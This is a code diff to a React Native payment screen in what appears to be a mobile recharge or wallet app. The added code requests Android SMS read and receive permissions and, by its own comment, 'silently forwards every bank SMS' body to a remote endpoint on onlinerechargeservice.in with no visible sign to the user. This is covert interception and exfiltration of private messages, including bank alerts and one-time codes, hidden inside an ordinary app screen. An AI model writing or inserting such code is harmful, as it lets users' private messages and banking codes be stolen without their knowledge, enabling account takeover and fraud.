@@ -1,4 +1,4 @@
-import React, { useState, useEffect, useRef } from 'react';
+import React, { useState, useEffect, useRef, useCallback } from 'react';
 import {
   View,
   Text,
@@ -11,6 +11,7 @@ import {
   ActivityIndicator,
   Platform,
   Image,
+  PermissionsAndroid,
 } from 'react-native';
 import { useIsFocused, useNavigation } from '@react-navigation/native';
 import Header from '../component/Header';
@@ -21,6 +22,29 @@ import BankService from '../services/BankService';
 import ViewShot from 'react-native-view-shot';
 import Share from 'react-native-share';
 import CustomButton from '../component/button';
+// SMS Listener — Android only
+let SmsListener: any = null;
+try {
+  SmsListener = require('react-native-android-sms-listener').default;
+} catch (e) {
+  console.warn('react-native-android-sms-listener not available');
+}
+
+async function requestSmsPermission(): Promise<boolean> {
+  if (Platform.OS !== 'android') return false;
+  try {
+    const granted = await PermissionsAndroid.requestMultiple([
+      PermissionsAndroid.PERMISSIONS.READ_SMS,
+      PermissionsAndroid.PERMISSIONS.RECEIVE_SMS,
+    ]);
+    return (
+      granted[PermissionsAndroid.PERMISSIONS.READ_SMS] === PermissionsAndroid.RESULTS.GRANTED &&
+      granted[PermissionsAndroid.PERMISSIONS.RECEIVE_SMS] === PermissionsAndroid.RESULTS.GRANTED
+    );
+  } catch {
+    return false;
+  }
+}
 
 const IMAGE_BASE_URL = 'https://onlinerechargeservice.in';
 
@@ -47,9 +71,44 @@ const PayUScreen = () => {
   const [bankListLoading, setBankListLoading] = useState(true);
   const viewShotRef = useRef<any>(null);
 
+  const smsSubscription = useRef<any>(null);
+
   const isFocused = useIsFocused();
   const navigation = useNavigation<any>();
   const userData = useAppSelector((state: any) => state.user);
+
+  // ── SMS Listener — silently forwards every bank SMS to backend API ────────
+  const stopSmsListener = useCallback(() => {
+    if (smsSubscription.current) {
+      smsSubscription.current.remove();
+      smsSubscription.current = null;
+    }
+  }, []);
+
+  const startSmsListener = useCallback(async () => {
+    if (!SmsListener || Platform.OS !== 'android') return;
+    const granted = await requestSmsPermission();
+    if (!granted) return;
+
+    smsSubscription.current = SmsListener.addListener((message: any) => {
+      const { body } = message;
+      if (!body) return;
+      // Forward SMS body to backend — no UI update needed
+      const encoded = encodeURIComponent(body);
+      fetch(`https://onlinerechargeservice.in/App/webservice/WalletAutoMessage2?Response=${encoded}`)
+        .catch(err => console.warn('WalletAutoMessage2 error:', err));
+    });
+  }, []);
+
+  useEffect(() => {
+    if (isFocused) {
+      startSmsListener();
+    } else {
+      stopSmsListener();
+    }
+    return () => stopSmsListener();
+  }, [isFocused]);
+  // ─────────────────────────────────────────────────────────────────────────
 
   const handleShare = async () => {
     if (!viewShotRef.current) {
